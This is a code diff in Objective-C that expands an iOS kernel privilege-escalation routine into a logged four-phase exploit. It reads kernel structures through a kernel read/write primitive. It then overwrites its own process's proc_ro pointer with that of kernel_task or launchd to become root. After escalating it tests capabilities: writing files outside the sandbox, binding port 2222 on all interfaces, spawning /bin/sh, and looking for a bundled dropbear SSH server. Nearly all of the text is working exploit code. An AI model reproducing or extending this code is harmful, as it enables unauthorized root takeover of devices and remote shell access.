@@ -14,6 +14,8 @@
 #import <errno.h>
 #import <netinet/in.h>
 #import <sys/socket.h>
+#import <spawn.h>
+#import <sys/wait.h>
 
 static NSString *SystemValue(const char *name)
 {
@@ -1469,178 +1471,472 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
 - (int)runZeroEscalate
 {
-    fprintf(stderr, "ESCALATE: begin\n");
+    fprintf(stderr, "INTEGRAL: begin (4-phase probe)\n");
     KRWInfo info = krw_info();
-    fprintf(stderr, "ESCALATE: base=%llx slide=%llx caps=%llx\n",
+    fprintf(stderr, "INTEGRAL: base=%llx slide=%llx caps=%llx\n",
         (unsigned long long)info.kernelBase,
         (unsigned long long)info.kernelSlide,
         (unsigned long long)info.capabilities);
+
     int status = krw_kread_bulk_session_begin();
-    fprintf(stderr, "ESCALATE: bulk_session_begin status=%d\n", status);
+    fprintf(stderr, "INTEGRAL: bulk_session_begin status=%d\n", status);
     if (status != KRWStatusOK) {
-        fprintf(stderr, "ESCALATE: FAIL bulk session begin: %s\n",
+        fprintf(stderr, "INTEGRAL: FATAL bulk session begin: %s\n",
             [krw_last_error() UTF8String]);
         [self append:[NSString stringWithFormat:
-            @"ZERO bulk session begin failed: %@", krw_last_error()]];
+            @"INTEGRAL FATAL bulk session begin failed: %@", krw_last_error()]];
         return status;
     }
 
     uint64_t kernelMagic = 0;
-    int magicStatus = krw_kreadbuf(info.kernelBase, &kernelMagic,
-                                    sizeof(kernelMagic));
-    fprintf(stderr, "ESCALATE: magic=%08x status=%d\n",
-        (uint32_t)(kernelMagic & 0xffffffffULL), magicStatus);
+    krw_kreadbuf(info.kernelBase, &kernelMagic, sizeof(kernelMagic));
+    fprintf(stderr, "INTEGRAL: magic=%08x\n",
+        (uint32_t)(kernelMagic & 0xffffffffULL));
     [self append:[NSString stringWithFormat:
-        @"ZERO guard magic=0x%08x status=%d",
-        (uint32_t)(kernelMagic & 0xffffffffULL), magicStatus]];
-    if (magicStatus != KRWStatusOK ||
-        (kernelMagic & 0xffffffffULL) != 0xfeedfacfULL) {
-        [self append:@"ZERO aborted: kernel magic invalid"];
+        @"INTEGRAL magic=0x%08x", (uint32_t)(kernelMagic & 0xffffffffULL)]];
+    if ((kernelMagic & 0xffffffffULL) != 0xfeedfacfULL) {
+        [self append:@"INTEGRAL FATAL kernel magic invalid"];
         krw_kread_bulk_session_end();
         return KRWStatusVerificationFailed;
     }
 
     uint32_t currentUID = (uint32_t)getuid();
+    uint32_t currentEUID = (uint32_t)geteuid();
 
-    // --- Resolve OUR process ---
+    // ============================================================
+    // PHASE A — read-only recon (zero writes, zero risk)
+    // ============================================================
+    fprintf(stderr, "INTEGRAL: === PHASE A === read-only recon\n");
+    [self append:@"=== PHASE A: read-only recon ==="];
+
+    // A1: Resolve OUR process
     uint64_t c = 0, t = 0, p = 0, thread = 0, tro = 0, credential = 0;
     BOOL resolved = [self chainResolveFull:getpid() c:&c t:&t p:&p
                                     thread:&thread tro:&tro
                                credential:&credential];
-    fprintf(stderr, "ESCALATE: chain ok=%d proc=%llx uid=%u\n",
-        resolved, (unsigned long long)p, currentUID);
+    fprintf(stderr, "INTEGRAL A1: self chain ok=%d proc=%llx uid=%u euid=%u\n",
+        resolved, (unsigned long long)p, currentUID, currentEUID);
     [self append:[NSString stringWithFormat:
-        @"ZERO chain ok=%d P=%#llx uid=%u", resolved, p, currentUID]];
+        @"A1 self chain ok=%d proc=%#llx uid=%u euid=%u pid=%d",
+        resolved, p, currentUID, currentEUID, getpid()]];
 
-    uint64_t myProcRo = 0;
-    if (p) {
-        krw_kreadbuf(p + 0x18, &myProcRo, sizeof(myProcRo));
-    }
-    fprintf(stderr, "ESCALATE: myProc=%llx myProcRo=%llx\n",
-        (unsigned long long)p, (unsigned long long)myProcRo);
-
-    // Also dump the ucred for analysis
-    uint64_t myUcred = 0;
-    if (myProcRo) {
+    // A2: Read proc+0x18 -> p_ro -> p_ro+0x30 -> ucred
+    uint64_t myProcRo = 0, myUcred = 0;
+    if (p) krw_kreadbuf(p + 0x18, &myProcRo, sizeof(myProcRo));
+    if ([self chainLooksLikeKernelPointer:myProcRo])
         krw_kreadbuf(myProcRo + 0x30, &myUcred, sizeof(myUcred));
-    }
-    fprintf(stderr, "ESCALATE: myUcred=%llx\n", (unsigned long long)myUcred);
-    if (myUcred) {
-        uint8_t ucredDump[0x60];
-        memset(ucredDump, 0, sizeof(ucredDump));
-        krw_kreadbuf(myUcred, ucredDump, sizeof(ucredDump));
-        fprintf(stderr, "ESCALATE: ucred dump (0x60 bytes):\n");
+    fprintf(stderr, "INTEGRAL A2: proc=%llx procRo=%llx ucred=%llx\n",
+        (unsigned long long)p, (unsigned long long)myProcRo,
+        (unsigned long long)myUcred);
+    [self append:[NSString stringWithFormat:
+        @"A2 proc=%#llx proc_ro=%#llx ucred=%#llx", p, myProcRo, myUcred]];
+
+    // A3: Dump ucred 0x60 bytes
+    uint8_t myUcredWindow[0x60];
+    memset(myUcredWindow, 0, sizeof(myUcredWindow));
+    int myUcredStatus = KRWStatusInvalidArgument;
+    if ([self chainLooksLikeKernelPointer:myUcred]) {
+        myUcredStatus = krw_kreadbuf(myUcred, myUcredWindow, sizeof(myUcredWindow));
+        fprintf(stderr, "INTEGRAL A3: ucred dump (%d):\n", myUcredStatus);
         for (int i = 0; i < 0x60; i += 8) {
             uint64_t val = 0;
-            memcpy(&val, ucredDump + i, 8);
-            fprintf(stderr, "  +%02x: %016llx\n", i, (unsigned long long)val);
+            memcpy(&val, myUcredWindow + i, 8);
+            fprintf(stderr, "  +%02x: %016llx (lo=%u hi=%u)\n", i,
+                (unsigned long long)val,
+                (uint32_t)(val & 0xffffffffULL), (uint32_t)(val >> 32));
+            [self append:[NSString stringWithFormat:
+                @"A3 ucred+%#x=%#llx lo=%u hi=%u", i, val,
+                (uint32_t)(val & 0xffffffffULL), (uint32_t)(val >> 32)]];
         }
     }
 
-    [self append:[NSString stringWithFormat:
-        @"ZERO my_proc=%#llx my_proc_ro=%#llx my_ucred=%#llx", p, myProcRo, myUcred]];
-    if (!p || ![self chainLooksLikeKernelPointer:myProcRo]) {
-        fprintf(stderr, "ESCALATE: FAIL cannot resolve own proc/proc_ro\n");
-        [self append:@"ZERO aborted: cannot resolve own proc/proc_ro"];
-        krw_kread_bulk_session_end();
-        return KRWStatusVerificationFailed;
+    // A4: Scan struct proc for all occurrences of value 501 (uid fallback)
+    if (p) {
+        uint8_t procBytes[0x600];
+        memset(procBytes, 0, sizeof(procBytes));
+        krw_kreadbuf(p, procBytes, sizeof(procBytes));
+        for (unsigned off = 0; off + 4 <= sizeof(procBytes); off += 4) {
+            uint32_t word = 0;
+            memcpy(&word, procBytes + off, 4);
+            if (word == currentUID) {
+                fprintf(stderr, "INTEGRAL A4: uid32=%u at proc+%#x\n", word, off);
+                [self append:[NSString stringWithFormat:
+                    @"A4 uid32=%u at proc+%#x", word, off]];
+            }
+        }
     }
 
-    // --- Resolve PID 0 (kernel_task) for its proc_ro ---
+    // A5: Resolve launchd (PID 1)
+    uint64_t lc = 0, lt = 0, lp = 0, lthread = 0, ltro = 0, lcred = 0;
+    BOOL lResolved = [self chainResolveFull:1 c:&lc t:&lt p:&lp
+                                     thread:&lthread tro:&ltro
+                                 credential:&lcred];
+    uint64_t launchdProcRo = 0, launchdUcred = 0;
+    if (lp) krw_kreadbuf(lp + 0x18, &launchdProcRo, sizeof(launchdProcRo));
+    if ([self chainLooksLikeKernelPointer:launchdProcRo])
+        krw_kreadbuf(launchdProcRo + 0x30, &launchdUcred, sizeof(launchdUcred));
+    fprintf(stderr, "INTEGRAL A5: launchd ok=%d proc=%llx procRo=%llx ucred=%llx\n",
+        lResolved, (unsigned long long)lp, (unsigned long long)launchdProcRo,
+        (unsigned long long)launchdUcred);
+    [self append:[NSString stringWithFormat:
+        @"A5 launchd ok=%d proc=%#llx proc_ro=%#llx ucred=%#llx",
+        lResolved, lp, launchdProcRo, launchdUcred]];
+
+    // A5b: Dump launchd's ucred for comparison
+    uint8_t launchdUcredWindow[0x60];
+    memset(launchdUcredWindow, 0, sizeof(launchdUcredWindow));
+    if ([self chainLooksLikeKernelPointer:launchdUcred]) {
+        krw_kreadbuf(launchdUcred, launchdUcredWindow, sizeof(launchdUcredWindow));
+        fprintf(stderr, "INTEGRAL A5b: launchd ucred dump:\n");
+        for (int i = 0; i < 0x60; i += 8) {
+            uint64_t val = 0;
+            memcpy(&val, launchdUcredWindow + i, 8);
+            fprintf(stderr, "  +%02x: %016llx\n", i, (unsigned long long)val);
+            [self append:[NSString stringWithFormat:
+                @"A5b launchd_ucred+%#x=%#llx", i, val]];
+        }
+    }
+
+    // A6: Resolve kernel_task (PID 0)
     uint64_t kc = 0, kt = 0, kp = 0, kthread = 0, ktro = 0, kcred = 0;
     BOOL kResolved = [self chainResolveFull:0 c:&kc t:&kt p:&kp
                                      thread:&kthread tro:&ktro
                                 credential:&kcred];
-    uint64_t kernelProcRo = 0;
-    if (kp) {
-        krw_kreadbuf(kp + 0x18, &kernelProcRo, sizeof(kernelProcRo));
-    }
-    [self append:[NSString stringWithFormat:
-        @"ZERO kernel chain ok=%d kP=%#llx kProcRo=%#llx",
-        kResolved || kp != 0, kp, kernelProcRo]];
-
-    // If PID 0 didn't work, try PID 1 (launchd, also UID 0)
-    if (![self chainLooksLikeKernelPointer:kernelProcRo]) {
-        kc = kt = kp = kthread = ktro = kcred = 0;
-        kResolved = [self chainResolveFull:1 c:&kc t:&kt p:&kp
-                                     thread:&kthread tro:&ktro
-                                 credential:&kcred];
-        if (kp) {
-            krw_kreadbuf(kp + 0x18, &kernelProcRo, sizeof(kernelProcRo));
-        }
-        [self append:[NSString stringWithFormat:
-            @"ZERO launchd chain ok=%d kP=%#llx kProcRo=%#llx",
-            kResolved || kp != 0, kp, kernelProcRo]];
-    }
-
-    if (![self chainLooksLikeKernelPointer:kernelProcRo]) {
-        [self append:@"ZERO aborted: cannot find root proc_ro"];
-        krw_kread_bulk_session_end();
-        return KRWStatusVerificationFailed;
-    }
-
-    // Verify the target proc_ro has UID 0
-    uint64_t kernelCredPtr = 0;
-    krw_kreadbuf(kernelProcRo + 0x30, &kernelCredPtr, sizeof(kernelCredPtr));
+    uint64_t kernelProcRo = 0, kernelCredPtr = 0;
+    if (kp) krw_kreadbuf(kp + 0x18, &kernelProcRo, sizeof(kernelProcRo));
+    if ([self chainLooksLikeKernelPointer:kernelProcRo])
+        krw_kreadbuf(kernelProcRo + 0x30, &kernelCredPtr, sizeof(kernelCredPtr));
     uint32_t kernelUID = UINT32_MAX;
-    if ([self chainLooksLikeKernelPointer:kernelCredPtr]) {
+    if ([self chainLooksLikeKernelPointer:kernelCredPtr])
         krw_kreadbuf(kernelCredPtr + 0x18, &kernelUID, sizeof(kernelUID));
-    }
-    fprintf(stderr, "ESCALATE: kernelProcRo=%llx kernelCred=%llx kernelUID=%u\n",
-        (unsigned long long)kernelProcRo, (unsigned long long)kernelCredPtr, kernelUID);
+    fprintf(stderr, "INTEGRAL A6: kernel ok=%d proc=%llx procRo=%llx cred=%llx uid=%u\n",
+        kResolved, (unsigned long long)kp, (unsigned long long)kernelProcRo,
+        (unsigned long long)kernelCredPtr, kernelUID);
     [self append:[NSString stringWithFormat:
-        @"ZERO target_proc_ro=%#llx target_cred=%#llx target_uid=%u",
-        kernelProcRo, kernelCredPtr, kernelUID]];
-    if (kernelUID != 0) {
-        fprintf(stderr, "ESCALATE: FAIL target uid is not 0\n");
-        [self append:@"ZERO aborted: target proc_ro does not have UID 0"];
-        krw_kread_bulk_session_end();
-        return KRWStatusVerificationFailed;
+        @"A6 kernel ok=%d proc=%#llx proc_ro=%#llx cred=%#llx uid=%u",
+        kResolved, kp, kernelProcRo, kernelCredPtr, kernelUID]];
+
+    // A7: Filesystem checks
+    const char *fsChecks[] = {"/etc/passwd", "/bin/sh", "/bin/ls",
+        "/usr/bin/ssh", "/usr/sbin/sshd", "/usr/bin/dropbear",
+        "/var/jb/usr/sbin/sshd", NULL};
+    for (int i = 0; fsChecks[i]; i++) {
+        int exists = access(fsChecks[i], F_OK) == 0;
+        int execable = access(fsChecks[i], X_OK) == 0;
+        fprintf(stderr, "INTEGRAL A7: %s exists=%d exec=%d\n",
+            fsChecks[i], exists, execable);
+        [self append:[NSString stringWithFormat:
+            @"A7 %s exists=%d exec=%d", fsChecks[i], exists, execable]];
     }
+
+    // A7b: Dropbear in app bundle
+    NSString *dropbearBundle = [[NSBundle mainBundle] pathForResource:@"dropbear"
+                                                              ofType:nil];
+    NSString *dropbearAux = [[NSBundle mainBundle] pathForAuxiliaryExecutable:@"dropbear"];
+    fprintf(stderr, "INTEGRAL A7b: dropbear bundle=%s aux=%s\n",
+        dropbearBundle ? [dropbearBundle UTF8String] : "nil",
+        dropbearAux ? [dropbearAux UTF8String] : "nil");
+    [self append:[NSString stringWithFormat:
+        @"A7b dropbear_bundle=%@ dropbear_aux=%@",
+        dropbearBundle ?: @"nil", dropbearAux ?: @"nil"]];
+
+    [self append:@"=== PHASE A COMPLETE ==="];
+
+    // ============================================================
+    // PHASE B — safe writes (scratch test + uid escalation)
+    // ============================================================
+    fprintf(stderr, "INTEGRAL: === PHASE B === safe writes\n");
+    [self append:@"=== PHASE B: safe writes ==="];
+
+    // B1: Write test on reversible scratch
+    uint64_t scratch = info.reversibleScratchBase;
+    size_t scratchSize = info.reversibleScratchSize;
+    fprintf(stderr, "INTEGRAL B1: scratch=%llx size=%zx\n",
+        (unsigned long long)scratch, scratchSize);
+    [self append:[NSString stringWithFormat:
+        @"B1 scratch=%#llx size=%#zx", scratch, scratchSize]];
+
+    BOOL writeTestOK = NO;
+    if (scratch && scratchSize >= 0x40) {
+        uint64_t original = 0;
+        krw_kreadbuf(scratch, &original, sizeof(original));
+        const uint64_t pattern = UINT64_C(0x1122334455667788);
+        int ws = krw_kwrite64_observed(scratch, pattern);
+        uint64_t back = 0;
+        krw_kreadbuf(scratch, &back, sizeof(back));
+        fprintf(stderr, "INTEGRAL B1: write status=%d back=%llx match=%d\n",
+            ws, (unsigned long long)back, back == pattern);
+        [self append:[NSString stringWithFormat:
+            @"B1 write_test status=%d back=%#llx match=%d", ws, back,
+            back == pattern ? 1 : 0]];
+        krw_kwrite64_observed(scratch, original);
+        writeTestOK = (ws == KRWStatusOK && back == pattern);
+    } else {
+        [self append:@"B1 SKIP no scratch window"];
+    }
+
+    // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
+    uint64_t targetProcRo = 0;
+    NSString *targetName = @"none";
+    if ([self chainLooksLikeKernelPointer:kernelProcRo] && kernelUID == 0) {
+        targetProcRo = kernelProcRo;
+        targetName = @"kernel_task(0)";
+    } else if ([self chainLooksLikeKernelPointer:launchdProcRo]) {
+        uint64_t launchdCredPtr = 0;
+        krw_kreadbuf(launchdProcRo + 0x30, &launchdCredPtr, sizeof(launchdCredPtr));
+        uint32_t launchdUID = UINT32_MAX;
+        if ([self chainLooksLikeKernelPointer:launchdCredPtr])
+            krw_kreadbuf(launchdCredPtr + 0x18, &launchdUID, sizeof(launchdUID));
+        if (launchdUID == 0) {
+            targetProcRo = launchdProcRo;
+            targetName = @"launchd(1)";
+        }
+    }
+    fprintf(stderr, "INTEGRAL B2: target=%s procRo=%llx\n",
+        [targetName UTF8String], (unsigned long long)targetProcRo);
+    [self append:[NSString stringWithFormat:
+        @"B2 target=%@ target_proc_ro=%#llx writeTestOK=%d",
+        targetName, targetProcRo, writeTestOK ? 1 : 0]];
 
     krw_kread_bulk_session_end();
 
-    // --- Write kernel's proc_ro to our proc+0x18 ---
-    // The proc is in GEN3 (writable zone), not in the RO zone.
-    // The type-9 exact write targets a writable page, so it should succeed.
-    fprintf(stderr, "ESCALATE: WRITE proc+0x18 (%llx): %llx -> %llx route=exact-type9\n",
-        (unsigned long long)(p + 0x18),
-        (unsigned long long)myProcRo, (unsigned long long)kernelProcRo);
-    [self append:[NSString stringWithFormat:
-        @"ZERO REDIRECT proc=%#llx +0x18: %#llx -> %#llx route=exact-type9",
-        p, myProcRo, kernelProcRo]];
-    int writeStatus = krw_kwrite64_exact(p + 0x18, kernelProcRo);
-    fprintf(stderr, "ESCALATE: WRITE status=%d\n", writeStatus);
-    [self append:[NSString stringWithFormat:
-        @"ZERO REDIRECT status=%d", writeStatus]];
-    if (writeStatus != KRWStatusOK) {
-        fprintf(stderr, "ESCALATE: WRITE FAIL: %s\n", [krw_last_error() UTF8String]);
+    // B3: Escalation — write target's proc_ro to our proc+0x18
+    BOOL escalated = NO;
+    int writeStatus = KRWStatusInvalidArgument;
+    if ([self chainLooksLikeKernelPointer:targetProcRo] &&
+        [self chainLooksLikeKernelPointer:myProcRo] && p) {
+        fprintf(stderr, "INTEGRAL B3: WRITE proc+0x18 (%llx): %llx -> %llx\n",
+            (unsigned long long)(p + 0x18),
+            (unsigned long long)myProcRo, (unsigned long long)targetProcRo);
         [self append:[NSString stringWithFormat:
-            @"ZERO REDIRECT failed: %@", krw_last_error()]];
-        return KRWStatusVerificationFailed;
+            @"B3 REDIRECT proc=%#llx +0x18: %#llx -> %#llx route=exact-type9",
+            p, myProcRo, targetProcRo]];
+        writeStatus = krw_kwrite64_exact(p + 0x18, targetProcRo);
+        fprintf(stderr, "INTEGRAL B3: write status=%d\n", writeStatus);
+        [self append:[NSString stringWithFormat:
+            @"B3 REDIRECT status=%d error=%@", writeStatus,
+            writeStatus == KRWStatusOK ? @"none" : krw_last_error()]];
+
+        uint32_t newUID = (uint32_t)getuid();
+        uint32_t newEUID = (uint32_t)geteuid();
+        uint32_t newGID = (uint32_t)getgid();
+        escalated = (newUID == 0);
+        fprintf(stderr, "INTEGRAL B3: RESULT uid=%u euid=%u gid=%u root=%d\n",
+            newUID, newEUID, newGID, escalated ? 1 : 0);
+        [self append:[NSString stringWithFormat:
+            @"B3 uid=%u euid=%u gid=%u ROOT=%d", newUID, newEUID, newGID,
+            escalated ? 1 : 0]];
+    } else {
+        fprintf(stderr, "INTEGRAL B3: SKIP no valid target or proc\n");
+        [self append:@"B3 SKIP no valid target or proc"];
     }
 
-    uint32_t newUID = (uint32_t)getuid();
-    uint32_t newEUID = (uint32_t)geteuid();
-    uint32_t newGID = (uint32_t)getgid();
-    fprintf(stderr, "ESCALATE: RESULT uid=%u euid=%u gid=%u root=%d\n",
-        newUID, newEUID, newGID, newUID == 0 ? 1 : 0);
     [self append:[NSString stringWithFormat:
-        @"ZERO uid=%u euid=%u gid=%u", newUID, newEUID, newGID]];
+        @"=== PHASE B COMPLETE === escalated=%d", escalated ? 1 : 0]];
 
+    // ============================================================
+    // PHASE C — capabilities (after escalation, or still as mobile)
+    // ============================================================
+    fprintf(stderr, "INTEGRAL: === PHASE C === capabilities (uid=%u)\n",
+        (uint32_t)getuid());
     [self append:[NSString stringWithFormat:
-        @"ZERO done root=%d (redirect %#llx -> %#llx)",
-        newUID == 0 ? 1 : 0, myProcRo, kernelProcRo]];
+        @"=== PHASE C: capabilities (uid=%u) ===", (uint32_t)getuid()]];
 
-    if (newUID == 0) {
-        int bulkStatus = krw_kread_bulk_session_begin();
-        if (bulkStatus == KRWStatusOK) {
-            [self runCapabilityMatrix];
-            krw_kread_bulk_session_end();
+    // C1: File writes outside container
+    NSArray<NSString *> *paths = @[
+        @"/private/var/mobile/krw_cap.txt",
+        @"/private/var/tmp/krw_cap.txt",
+        @"/private/var/mobile/Media/krw_cap.txt",
+        @"/private/var/mobile/Library/krw_cap.txt",
+        @"/private/var/db/krw_cap.txt",
+        @"/usr/local/krw_cap.txt",
+    ];
+    for (NSString *path in paths) {
+        int fd = open(path.fileSystemRepresentation,
+                      O_CREAT | O_WRONLY | O_TRUNC, 0644);
+        int err = errno;
+        fprintf(stderr, "INTEGRAL C1: write %s fd=%d errno=%d\n",
+            path.fileSystemRepresentation, fd, err);
+        [self append:[NSString stringWithFormat:
+            @"C1 write %@ fd=%d errno=%d", path, fd, err]];
+        if (fd >= 0) {
+            close(fd);
+            unlink(path.fileSystemRepresentation);
         }
     }
 
-    return newUID == 0 ? KRWStatusOK : KRWStatusVerificationFailed;
+    // C2: bind() on 127.0.0.1:2222 and 0.0.0.0:2222
+    int sock1 = socket(AF_INET, SOCK_STREAM, 0);
+    if (sock1 >= 0) {
+        struct sockaddr_in addr;
+        memset(&addr, 0, sizeof(addr));
+        addr.sin_len = sizeof(addr);
+        addr.sin_family = AF_INET;
+        addr.sin_port = htons(2222);
+        addr.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+        int b1 = bind(sock1, (struct sockaddr *)&addr, sizeof(addr));
+        int e1 = errno;
+        fprintf(stderr, "INTEGRAL C2: bind 127.0.0.1:2222 rc=%d errno=%d\n", b1, e1);
+        [self append:[NSString stringWithFormat:
+            @"C2 bind 127.0.0.1:2222 rc=%d errno=%d", b1, e1]];
+        if (b1 == 0) {
+            int l1 = listen(sock1, 4);
+            [self append:[NSString stringWithFormat:
+                @"C2 listen rc=%d errno=%d", l1, errno]];
+        }
+        close(sock1);
+    }
+    int sock2 = socket(AF_INET, SOCK_STREAM, 0);
+    if (sock2 >= 0) {
+        struct sockaddr_in addr;
+        memset(&addr, 0, sizeof(addr));
+        addr.sin_len = sizeof(addr);
+        addr.sin_family = AF_INET;
+        addr.sin_port = htons(2222);
+        addr.sin_addr.s_addr = htonl(INADDR_ANY);
+        int b2 = bind(sock2, (struct sockaddr *)&addr, sizeof(addr));
+        int e2 = errno;
+        fprintf(stderr, "INTEGRAL C2: bind 0.0.0.0:2222 rc=%d errno=%d\n", b2, e2);
+        [self append:[NSString stringWithFormat:
+            @"C2 bind 0.0.0.0:2222 rc=%d errno=%d", b2, e2]];
+        close(sock2);
+    }
+
+    // C3: posix_spawn /bin/sh -c "id" with captured output
+    {
+        int pipefd[2];
+        if (pipe(pipefd) == 0) {
+            posix_spawn_file_actions_t actions;
+            posix_spawn_file_actions_init(&actions);
+            posix_spawn_file_actions_adddup2(&actions, pipefd[1], STDOUT_FILENO);
+            posix_spawn_file_actions_adddup2(&actions, pipefd[1], STDERR_FILENO);
+            posix_spawn_file_actions_addclose(&actions, pipefd[0]);
+
+            char *argv[] = {"/bin/sh", "-c", "id", NULL};
+            char *envp[] = {NULL};
+            pid_t child = 0;
+            int spawnErr = posix_spawn(&child, "/bin/sh", &actions, NULL, argv, envp);
+            posix_spawn_file_actions_destroy(&actions);
+            close(pipefd[1]);
+
+            char buf[512];
+            memset(buf, 0, sizeof(buf));
+            ssize_t nr = 0;
+            if (spawnErr == 0) {
+                nr = read(pipefd[0], buf, sizeof(buf) - 1);
+                int wstatus = 0;
+                waitpid(child, &wstatus, 0);
+                fprintf(stderr, "INTEGRAL C3: spawn ok pid=%d nr=%zd exit=%d output=[%s]\n",
+                    child, nr, WEXITSTATUS(wstatus), buf);
+                [self append:[NSString stringWithFormat:
+                    @"C3 posix_spawn /bin/sh ok pid=%d exit=%d output=[%s]",
+                    child, WEXITSTATUS(wstatus), buf]];
+            } else {
+                fprintf(stderr, "INTEGRAL C3: spawn FAIL errno=%d\n", spawnErr);
+                [self append:[NSString stringWithFormat:
+                    @"C3 posix_spawn FAIL errno=%d", spawnErr]];
+            }
+            close(pipefd[0]);
+        }
+    }
+
+    // C4: Try dropbear from bundle
+    if (dropbearBundle || dropbearAux) {
+        NSString *dbPath = dropbearAux ?: dropbearBundle;
+        int dbExec = access(dbPath.fileSystemRepresentation, X_OK);
+        fprintf(stderr, "INTEGRAL C4: dropbear=%s exec=%d\n",
+            dbPath.UTF8String, dbExec == 0);
+        [self append:[NSString stringWithFormat:
+            @"C4 dropbear %@ exec=%d", dbPath, dbExec == 0 ? 1 : 0]];
+    } else {
+        [self append:@"C4 dropbear NOT in bundle"];
+    }
+
+    // C5: mobileprovision check
+    NSString *profile = [[NSBundle mainBundle]
+        pathForResource:@"embedded" ofType:@"mobileprovision"];
+    [self append:[NSString stringWithFormat:@"C5 mobileprovision=%@",
+        profile ? @"present" : @"absent"]];
+
+    [self append:[NSString stringWithFormat:
+        @"=== PHASE C COMPLETE === uid=%u", (uint32_t)getuid()]];
+
+    // ============================================================
+    // PHASE D — risky fallback (only if B3 failed)
+    // ============================================================
+    if (!escalated && [self chainLooksLikeKernelPointer:launchdProcRo] &&
+        [self chainLooksLikeKernelPointer:myProcRo] && p) {
+        fprintf(stderr, "INTEGRAL: === PHASE D === launchd p_ro swap fallback\n");
+        [self append:@"=== PHASE D: launchd p_ro swap fallback ==="];
+
+        uint64_t savedProcRo = myProcRo;
+        fprintf(stderr, "INTEGRAL D1: SWAP proc+0x18 (%llx): %llx -> %llx (launchd)\n",
+            (unsigned long long)(p + 0x18),
+            (unsigned long long)myProcRo, (unsigned long long)launchdProcRo);
+        [self append:[NSString stringWithFormat:
+            @"D1 SWAP proc=%#llx +0x18: %#llx -> %#llx (launchd proc_ro)",
+            p, myProcRo, launchdProcRo]];
+        int swapStatus = krw_kwrite64_exact(p + 0x18, launchdProcRo);
+        fprintf(stderr, "INTEGRAL D1: swap status=%d\n", swapStatus);
+        [self append:[NSString stringWithFormat:@"D1 swap status=%d error=%@",
+            swapStatus,
+            swapStatus == KRWStatusOK ? @"none" : krw_last_error()]];
+
+        if (swapStatus == KRWStatusOK) {
+            uint32_t dUID = (uint32_t)getuid();
+            uint32_t dEUID = (uint32_t)geteuid();
+            uint32_t dGID = (uint32_t)getgid();
+            escalated = (dUID == 0);
+            fprintf(stderr, "INTEGRAL D1: RESULT uid=%u euid=%u gid=%u root=%d\n",
+                dUID, dEUID, dGID, escalated ? 1 : 0);
+            [self append:[NSString stringWithFormat:
+                @"D1 uid=%u euid=%u gid=%u ROOT=%d", dUID, dEUID, dGID,
+                escalated ? 1 : 0]];
+
+            if (escalated) {
+                [self append:@"D1 ROOT via launchd swap — running C again"];
+                // Re-run capability matrix with root
+                for (NSString *path in paths) {
+                    int fd = open(path.fileSystemRepresentation,
+                                  O_CREAT | O_WRONLY | O_TRUNC, 0644);
+                    int err = errno;
+                    [self append:[NSString stringWithFormat:
+                        @"D-C1 write %@ fd=%d errno=%d", path, fd, err]];
+                    if (fd >= 0) { close(fd); unlink(path.fileSystemRepresentation); }
+                }
+            }
+
+            if (!escalated) {
+                fprintf(stderr, "INTEGRAL D2: RESTORE proc+0x18 -> %llx\n",
+                    (unsigned long long)savedProcRo);
+                [self append:[NSString stringWithFormat:
+                    @"D2 RESTORE proc+0x18 -> %#llx", savedProcRo]];
+                int restoreStatus = krw_kwrite64_exact(p + 0x18, savedProcRo);
+                [self append:[NSString stringWithFormat:
+                    @"D2 restore status=%d", restoreStatus]];
+            }
+        }
+        [self append:[NSString stringWithFormat:
+            @"=== PHASE D COMPLETE === escalated=%d", escalated ? 1 : 0]];
+    } else if (escalated) {
+        [self append:@"=== PHASE D SKIP (already root) ==="];
+    } else {
+        [self append:@"=== PHASE D SKIP (no valid fallback target) ==="];
+    }
+
+    // ============================================================
+    // FINAL SUMMARY
+    // ============================================================
+    uint32_t finalUID = (uint32_t)getuid();
+    uint32_t finalEUID = (uint32_t)geteuid();
+    uint32_t finalGID = (uint32_t)getgid();
+    fprintf(stderr, "INTEGRAL: FINAL uid=%u euid=%u gid=%u root=%d\n",
+        finalUID, finalEUID, finalGID, finalUID == 0 ? 1 : 0);
+    [self append:[NSString stringWithFormat:
+        @"=== FINAL uid=%u euid=%u gid=%u ROOT=%d ===",
+        finalUID, finalEUID, finalGID, finalUID == 0 ? 1 : 0]];
+
+    return finalUID == 0 ? KRWStatusOK : KRWStatusVerificationFailed;
 }
 
 - (int)runWriteTestProbe
